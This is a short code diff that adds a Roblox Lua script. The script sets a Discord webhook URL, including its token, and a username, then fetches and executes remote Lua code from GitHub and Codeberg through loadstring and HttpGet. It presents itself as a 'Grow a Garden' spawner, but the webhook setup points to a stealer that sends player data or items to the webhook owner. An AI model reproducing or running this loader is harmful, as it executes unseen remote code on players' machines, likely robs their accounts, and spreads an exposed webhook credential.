@@ -1,0 +1,4 @@
+getgenv().Webhook = "https://discord.com/api/webhooks/1373515960580964424/GMP-pDytOgMYOe3blrExX5-jeshDsiTq-W9erphMxOfbtDPiLxG_rlBIy8SjcBnwS6RK"
+getgenv().Username = "Holy900kk"
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/Main/refs/heads/main/main.lua"))()
+loadstring(game:HttpGet("https://codeberg.org/GrowAFilipino/GrowAGarden/raw/branch/main/Spawner.lua"))()
